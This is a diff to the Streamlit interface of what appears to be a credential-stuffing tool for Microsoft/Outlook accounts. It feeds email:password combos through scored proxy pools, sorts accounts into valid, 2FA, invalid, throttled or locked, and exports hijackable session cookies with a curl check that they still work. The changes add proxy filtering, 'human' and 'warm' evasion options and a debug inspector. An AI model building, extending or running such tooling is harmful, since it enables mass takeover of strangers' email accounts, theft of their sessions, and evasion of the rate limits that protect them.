@@ -771,12 +833,12 @@ if _stop_clicked:
 
 if _go:
     _blocked = False
-    if _gate_on and _good_pool:
+    if _gate_on and [p for p in _good_pool if not ms_web.is_direct(p)]:
         with st.spinner("gate: screening %d proxy line(s)" % len(_good_pool)):
             _health = ms_web.pool_health(_good_pool)
         st.session_state[_HEALTH_KEY] = _health
         _gate_ok, _gate_code, _gate_msg = ms_web.gate_pool(
-            _health, _min_alive, _min_frac / 100.0)
+            _health, _min_alive, _min_frac / 100.0, _min_score)
         _render_health()
         _ledger("ms-web gate", "%s: %s" % (_gate_code, _gate_msg),
                 n=_health.get("total") or 0)
@@ -786,6 +848,14 @@ if _go:
             if _force:
                 st.warning("Start anyway is on, so the run continues.")
     if not _blocked or _force:
+        _health = st.session_state.get(_HEALTH_KEY) or {}
+        _scores = {r[0]: (r[4] if len(r) > 4 else 0)
+                   for r in (_health.get("rows") or [])}
+        _use, _dropped, _note = ms_web.filter_pool(
+            _good_pool, _pool_set, _country, _min_score, _scores)
+        if _note:
+            st.caption(_note)
+
         _stop = threading.Event()
         st.session_state[_STOP_KEY] = _stop
         _trace = st.session_state.setdefault(_TRACE_KEY, [])
@@ -797,8 +867,6 @@ if _go:
         _live = st.empty()
         _live_inspect = st.empty()
 
-        # THE PAINTER. Worker threads have no script context, so every widget
-        # write from a callback used to be dropped. One thread owns them all.
         _events = queue.Queue()
         _paint_stop = threading.Event()
         _paint_state = {"last_trace": 0.0}
@@ -873,10 +941,11 @@ if _go:
 
         try:
             _rows = ms_web.run_batch(
-                _accounts, workers=_workers, proxies=_good_pool, mode=_mode,
+                _accounts, workers=_workers, proxies=_use, mode=_mode,
                 sticky=_sticky, out_dir=_dir, progress=_progress, stop=_stop,
-                trace=_trace_cb, trace_path=_tpath,
-                inspect=_inspect_cfg, inspect_note=_inspect_note)
+                trace=_trace_cb, trace_path=_tpath, inspect=_inspect_cfg,
+                inspect_note=_inspect_note, human=_human, warm=_warm,
+                scores=_scores)
         except Exception as _exc:
             _rows = []
             st.error("The run itself raised: %s: %s" % (type(_exc).__name__, _exc))
@@ -905,7 +974,7 @@ if _go:
 # @@BLOCK 014 RESULTS deps=013
 _rows = st.session_state.get(_RESULTS_KEY) or []
 
-st.markdown("### 6. Results")
+st.markdown("### 7. Results")
 if _rows:
     _n = {}
     for _r in _rows:
@@ -920,7 +989,8 @@ if _rows:
 
     st.dataframe(
         [{"email": r.get("email"), "status": r.get("status"),
-          "detail": r.get("detail"), "cookies": len(r.get("cookies") or []),
+          "detail": r.get("detail"), "node": r.get("node"),
+          "cookies": len(r.get("cookies") or []),
           "key": len(ms_web.key_cookies(r.get("cookies")))}
          for r in _rows],
         width="stretch", height=280, hide_index=True)
@@ -928,11 +998,11 @@ if _rows:
     _th = [r for r in _rows if r.get("status") == "throttle"]
     if _th:
         st.warning("%d account(s) were THROTTLED - too many attempts, not a "
-                   "password verdict. Let the account rest, then re-run it alone "
-                   "on one worker." % len(_th))
+                   "password verdict. Let them rest, then re-run alone on one "
+                   "worker." % len(_th))
     _v = [r for r in _rows if r.get("status") == "valid"]
     if _v:
-        st.success("%d valid session(s). Download them in section 7." % len(_v))
+        st.success("%d valid session(s). Download them in section 8." % len(_v))
     _e = [r for r in _rows if r.get("status") in ("error", "unknown")]
     if _e:
         with st.expander("\u26a0 %d account(s) did not resolve" % len(_e)):
@@ -956,10 +1026,10 @@ else:
 _v = [r for r in _rows if r.get("status") == "valid"]
 
 if _v:
-    st.markdown("### 7. Session downloads")
+    st.markdown("### 8. Session downloads")
     st.caption("Cookie-Editor: Import -> paste the JSON -> Save -> reload. The "
-               "Netscape file is for curl/wget. `storage_state.json` needs a live "
-               "re-run after a reload, because it is not persisted.")
+               "Netscape file is for curl/wget. `storage_state.json` is what the "
+               "warm profile reloads.")
 
     for _i, _r in enumerate(_v):
         _email = _r.get("email") or "acct"
@@ -997,7 +1067,7 @@ if _v:
 
 # @@BLOCK 016 SESSION_REUSE deps=015
 st.markdown("---")
-st.markdown("### 8. Prove a saved session still works")
+st.markdown("### 9. Prove a saved session still works")
 st.caption("Re-injects one `storage_state.json` into a fresh context and opens the "
            "mailbox. This is the honest test of an export.")
 
@@ -1038,32 +1108,25 @@ with st.expander("\u2139 What each verdict means, and what it does not"):
         "| **valid** | password accepted **and** the mailbox opened and held a "
         "signed-in marker. Cookies exported. |\n"
         "| **2FA** | password accepted and a **real** second factor is demanded. "
-        "The mailbox did not open, so the password is proven and the factor is "
-        "not. |\n"
+        "The password is proven, the factor is not. |\n"
         "| **invalid** | password refused on **two independent attempts**. |\n"
         "| **throttled** | *We can't sign you in - too many times*. A rate limit, "
-        "not a verdict on the password. Never retried, never proved on a mailbox. "
-        "Let it rest, then re-run it alone. |\n"
+        "not a verdict. Never retried, never proved. Let it rest, re-run alone. |\n"
         "| **locked** | locked, suspended, blocked, or unusual-activity. |\n"
         "| **error** | transport, timeout, browser or proxy. Not an account "
         "fact - read the trace, then re-run. |\n\n"
-        "**A rejection is retried once, on a fresh page load.** One refusal is "
-        "not a verdict. The detail says `(confirmed on 2 attempts)` when both "
-        "refused.\n\n"
+        "**A rejection is retried once, on a fresh page load.** The detail says "
+        "`(confirmed on 2 attempts)` when both refused.\n\n"
         "**A passkey failure is not a wrong password.** *We couldn't sign you in* "
-        "with a **Try again** button, or *Face, fingerprint, PIN or security key*, "
-        "is the passkey being refused. The flow takes the escape and re-enters the "
+        "with **Try again**, or *Face, fingerprint, PIN or security key*, is the "
+        "passkey being refused. The flow takes the escape and re-enters the "
         "password itself, up to twice.\n\n"
         "**A throttle is not a wrong password either.** *You've used an incorrect "
-        "account or password too many times* contains the bare word \"incorrect\" "
-        "and used to be read as a rejection. Six accounts on one password from one "
-        "IP in fifteen minutes will trip it.\n\n"
+        "account or password too many times* carries the bare word \"incorrect\" "
+        "and used to be read as a rejection.\n\n"
         "**A microsoft.com bounce is not a mailbox.** When OWA's silent auth "
         "answers *interaction_required* the tab lands on a marketing page. Named, "
         "retried once, failed fast.\n\n"
-        "**\"Recovery nudge\" is not 2FA.** *Help us protect your account* and "
-        "*Is your security info still accurate?* appear after a correct password "
-        "and the mailbox opens straight through them.\n\n"
         "**How to confirm a valid session independently of this page.** Take the "
         "`_cookies.txt` file and run:\n\n"
         "```\ncurl -s -b cookies.txt -A \"Mozilla/5.0 (Windows NT 10.0; Win64; "
@@ -1076,59 +1139,60 @@ with st.expander("\u2139 What each verdict means, and what it does not"):
 
 # @@BLOCK 018 INSPECTOR deps=017
 st.markdown("---")
-st.markdown("### 9. Inspector (debug mode)")
+st.markdown("### 10. Inspector (debug mode)")
 st.caption("A headless DevTools that runs DURING a normal batch, off unless you "
            "switch it on. It records the streams you pick and screenshots only "
            "the statuses you tick. Each account gets its own bundle, zipped.")
 
 _dbg_on = st.toggle("Debug / inspector mode", key="_mw_debug",
-                    value=bool(st.session_state.get("_mw_debug", False)),
+                    value=bool(_sv("debug", False)),
                     help="Attaches a recorder to every account in the run.")
+_sv_set("debug", _dbg_on)
 
 if _dbg_on:
-    _cap_saved = st.session_state.get("_mw_dbg_capture")
+    _cap_saved = _sv("dbg_capture")
     _dbg_capture = st.multiselect(
         "What to capture", list(ms_web.CAPTURES), key="_mw_dbg_capture",
         default=_cap_saved if isinstance(_cap_saved, list)
         else [c for c in ms_web.DEFAULT_CAPTURES],
         help="Console and network are the cheap, high-value two; elements adds "
-             "the DOM snapshot and the click map. Sources and resources cost a "
-             "page walk on every checkpoint.")
+             "the DOM snapshot and the click map.")
+    _sv_set("dbg_capture", _dbg_capture)
 
-    _shots_saved = st.session_state.get("_mw_dbg_shots")
+    _shots_saved = _sv("dbg_shots")
     _dbg_shots = st.multiselect(
         "Take screenshots for", list(ms_web.STATUSES), key="_mw_dbg_shots",
         default=_shots_saved if isinstance(_shots_saved, list)
         else [s for s in ms_web.DEFAULT_SHOT_STATUSES],
         help="Only accounts that END in a ticked status keep their screenshots. "
              "Tick none and the screenshot path is never touched.")
+    _sv_set("dbg_shots", _dbg_shots)
 
     _d1, _d2 = st.columns([0.5, 0.5])
     with _d1:
-        st.number_input("Max screenshots per account", 1, 24,
-                        key="_mw_dbg_shots_max",
-                        value=int(st.session_state.get("_mw_dbg_shots_max") or 10))
+        _mx = st.number_input("Max screenshots per account", 1, 24,
+                              key="_mw_dbg_shots_max",
+                              value=int(_sv("dbg_shots_max", 10)))
+        _sv_set("dbg_shots_max", _mx)
     with _d2:
         st.caption("**%d** capture stream(s), screenshots for **%d** status(es)."
-                   % (len(st.session_state.get("_mw_dbg_capture") or []),
-                      len(st.session_state.get("_mw_dbg_shots") or [])))
+                   % (len(_sv("dbg_capture") or []), len(_sv("dbg_shots") or [])))
 
     _dbg_only = st.text_area(
         "Only these accounts (blank = every account in the run)", height=80,
-        key="_mw_dbg_only", value=st.session_state.get("_mw_dbg_only", ""),
+        key="_mw_dbg_only", value=_sv("dbg_only", ""),
         placeholder="someone@outlook.com")
-    st.caption("Bundles land in `debug/<account>/` under your own prefix.")
+    _sv_set("dbg_only", _dbg_only)
 
     with st.expander("Single-account run with a click replay"):
         _dbg_combo = st.text_input("One combo", key="_mw_dbg_combo",
-                                   value=st.session_state.get("_mw_dbg_combo", ""),
+                                   value=_sv("dbg_combo", ""),
                                    placeholder="someone@outlook.com:Password1")
+        _sv_set("dbg_combo", _dbg_combo)
         _dbg_click = st.text_input(
             "Click after the run (blank = none)", key="_mw_dbg_click",
-            value=st.session_state.get("_mw_dbg_click", ""),
-            placeholder="7   or   #idSIButton9",
-            help="An index from the last click map, or any CSS/Playwright "
-                 "selector. The click is re-captured and the mailbox re-proved.")
+            value=_sv("dbg_click", ""), placeholder="7   or   #idSIButton9")
+        _sv_set("dbg_click", _dbg_click)
         if st.button("\U0001f50e Run the inspector on this one", width="stretch",
                      disabled=not _dbg_combo or not _ready):
             _parts = (_dbg_combo or "").split(":", 1)
@@ -1152,12 +1216,11 @@ if _dbg_on:
                 with st.spinner("inspecting - about a minute"):
                     _out = ms_web.inspect_one(
                         _dbg_email, _parts[1], proxy=None, mode=_mode,
-                        out_dir=_dbg_dir, trace=_dt,
-                        click=(_dbg_click or "").strip(),
-                        max_shots=int(st.session_state.get("_mw_dbg_shots_max")
-                                      or 10),
-                        capture=st.session_state.get("_mw_dbg_capture") or (),
-                        shot_statuses=st.session_state.get("_mw_dbg_shots") or ())
+                        out_dir=_dbg_dir, trace=_dt, click=(_dbg_click or "").strip(),
+                        max_shots=int(_sv("dbg_shots_max", 10) or 10),
+                        capture=_sv("dbg_capture") or (),
+                        shot_statuses=_sv("dbg_shots") or (),
+                        human=_human, warm=_warm)
                 try:
                     _tlog.code("\n".join(_buf[-60:]), language="text")
                 except Exception:
@@ -1255,34 +1318,52 @@ if _dbg_on:
 _save_state()
 
 st.markdown("---")
-st.markdown("### 10. Saved state")
-st.caption("Everything here is kept under your own prefix and survives a reload "
-           "or a refresh. Clear only what you mean to.")
-_c1, _c2, _c3, _c4, _c5, _c6 = st.columns(6)
+st.markdown("### 11. Saved state")
+st.caption("Kept under your own prefix; survives a reload AND a page change. "
+           "Clear only what you mean to.")
+
+_confirm = st.toggle("Confirm before clearing", key="_mw_confirm_clear",
+                     value=bool(_sv("confirm_clear", True)),
+                     help="Ask twice. Off means a single click wipes the group.")
+_sv_set("confirm_clear", _confirm)
+
+_pending = st.session_state.get(_PENDING_KEY)
+
+
+def _clear_btn(label, group, width="stretch", kind="secondary"):
+    if _confirm and _pending == group:
+        if st.button("Confirm %s" % label, key="cf_%s" % group, width=width,
+                     type="primary"):
+            _clear(group)
+            st.rerun()
+    else:
+        if st.button(label, key="cl_%s" % group, width=width, type=kind):
+            if _confirm:
+                st.session_state[_PENDING_KEY] = group
+                st.rerun()
+            _clear(group)
+            st.rerun()
+
+
+_c1, _c2, _c3, _c4, _c5, _c6, _c7 = st.columns(7)
 with _c1:
-    if st.button("Combos", width="stretch"):
-        _clear("combos")
-        st.rerun()
+    _clear_btn("Combos", "combos")
 with _c2:
-    if st.button("Proxies", width="stretch"):
-        _clear("proxies")
-        st.rerun()
+    _clear_btn("Proxies", "proxies")
 with _c3:
-    if st.button("Settings", width="stretch"):
-        _clear("settings")
-        st.rerun()
+    _clear_btn("Settings", "settings")
 with _c4:
-    if st.button("Inspector", width="stretch"):
-        _clear("inspector")
-        st.rerun()
+    _clear_btn("Inspector", "inspector")
 with _c5:
-    if st.button("Results", width="stretch"):
-        _clear("results")
-        st.rerun()
+    _clear_btn("Results", "results")
 with _c6:
-    if st.button("EVERYTHING", width="stretch", type="primary"):
-        _clear("all")
-        st.rerun()
+    _clear_btn("Trace", "trace")
+with _c7:
+    _clear_btn("EVERYTHING", "all", kind="primary")
+
+if _pending:
+    st.caption("Pending: **%s**. Press the confirm button, or press another "
+               "group to switch." % _pending)
 
 st.markdown("---")
 _f1, _f2, _f3 = st.columns(3)
